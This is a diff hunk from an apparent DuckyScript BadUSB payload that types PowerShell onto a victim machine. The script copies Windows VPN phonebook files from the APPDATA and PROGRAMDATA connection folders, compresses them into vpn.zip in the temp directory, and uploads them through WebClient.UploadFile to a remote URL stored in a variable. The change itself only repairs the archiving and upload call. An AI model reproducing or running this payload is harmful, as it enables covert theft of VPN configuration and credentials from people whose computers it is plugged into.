@@ -17,6 +17,6 @@ STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$o=$env:TE
 STRING  $o){rm $o -Recurse -Force};mkdir $o|Out-Null;Copy-Item
 STRING  "$env:APPDATA\Microsoft\Network\Connections\Pbk" $o -Recurse -Force -EA 0;Get-ChildItem
 STRING  "$env:PROGRAMDATA\Microsoft\Network\Connections\Pbk" -EA 0|Copy-Item -Destination $o -Force
-STRING  -EA 0 2>$null;Compress-Archive -Path ($o+'\*') -DestinationPath ($env:TEMP+'\vpn.zip')
-STRING  -Force;UD $env:TEMP+'\vpn.zip'"
+STRING  -EA 0 2>$null;Compress-Archive -Path (Get-ChildItem ($o+'\*')|%{$_.FullName}) -DestinationPath
+STRING  ($env:TEMP+'\vpn.zip') -Force;UD ($env:TEMP+'\vpn.zip')"
 ENTER
